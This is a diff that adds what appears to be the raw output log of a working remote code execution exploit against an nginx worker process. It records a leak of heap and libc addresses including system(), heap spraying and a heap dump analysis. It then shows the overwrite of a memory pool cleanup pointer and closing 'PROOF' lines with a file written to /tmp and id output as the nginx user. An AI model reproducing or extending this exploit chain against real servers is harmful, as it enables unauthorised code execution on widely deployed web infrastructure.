@@ -1,0 +1,23 @@
+[*] worker=2747899 heap=0x56d3cca77000-0x56d3ccb08000 libc=0x759420f31000 system=0x759420f742c0 cmd_ptr=0x56d3cca9e680
+[0.08] warmup+leak done len(args)=2100
+leak[1729]=0x75942267a2e0 leak[1489]=0x56d3cca9e618 libc_base-lr=-0x17492e0 hr-heap_lo=0x27618
+[*] runtime yyyy=0x7128 target=2871 (block 0x56d3ccb70000, 52 cands, pred_cv=0x56d3ccb75e30)
+[0.70] a partial sent urilen=6170
+[4.26] parked; sprays=8 postv=24 empties=10 fills=6
+[4.52] a completed
+worker host pid: 2747899
+heap range: 56d3cca77000-56d3ccb8c000 (size 0x115000)
+dumped 1134592 bytes to /root/phase10_tx/c7lab/heapdump_v5r.bin
+== inline analysis ==
+S find: 0xfc040
+S=0xfc040 H0=0xfc030 esc_end=0xfe0b0 off_from_S=0x2070 tail=2871b7ccd3560000802cb7ccd3560000
+cmd holder off: 0x27680
+tiled runs: [('0x88650', 167), ('0x8be90', 167), ('0x8f6d0', 167), ('0x92f10', 167), ('0x96750', 167), ('0x99f90', 167), ('0x9d9e0', 167), ('0xa5e80', 167), ('0xa98d0', 167), ('0xad320', 167), ('0xb0d70', 167), ('0xb47c0', 167), ('0xb8210', 167), ('0xbbc60', 167), ('0xbf6b0', 167), ('0xc3100', 167), ('0xc6b50', 167), ('0xca5a0', 167), ('0xcdff0', 167), ('0xd1a40', 167), ('0xd5490', 167), ('0xd8ee0', 167), ('0xdc930', 167), ('0xe0380', 167), ('0xe3dd0', 167), ('0xe7820', 167), ('0xeb270', 167), ('0xeecc0', 167), ('0xf2710', 167), ('0xf6160', 167), ('0xf9bb0', 167), ('0x1000b0', 167)]
+v pool chunk=0xfe060 pool=0xfe070 last=0x2542322542322542 end=0x4232254232254232 next=0x3225423225423225 max=0x4232254232254232 cleanup=0x56d3ccb77128 large=0x4232254232254232
+v cleanup field off=0xfe0b0 value=0x56d3ccb77128 (rel 0x100128) T=field-S=0x2070
+cleanup block abs=0x56d3ccb70000 rel=0xf9000
+candidates in block: 52 ['0x56d3ccb77128', '0x56d3ccb77140', '0x56d3ccb77158', '0x56d3ccb77170', '0x56d3ccb77230', '0x56d3ccb77248', '0x56d3ccb77260', '0x56d3ccb77278']
+chosen yyyy=0x7128 target_hex=2871
+[5.65] v closed
+PROOF: -rw-r--r-- 1 nginx nginx 48 Dec 18 02:53 /tmp/rce_proof
+uid=999(nginx) gid=998(nginx) groups=998(nginx)
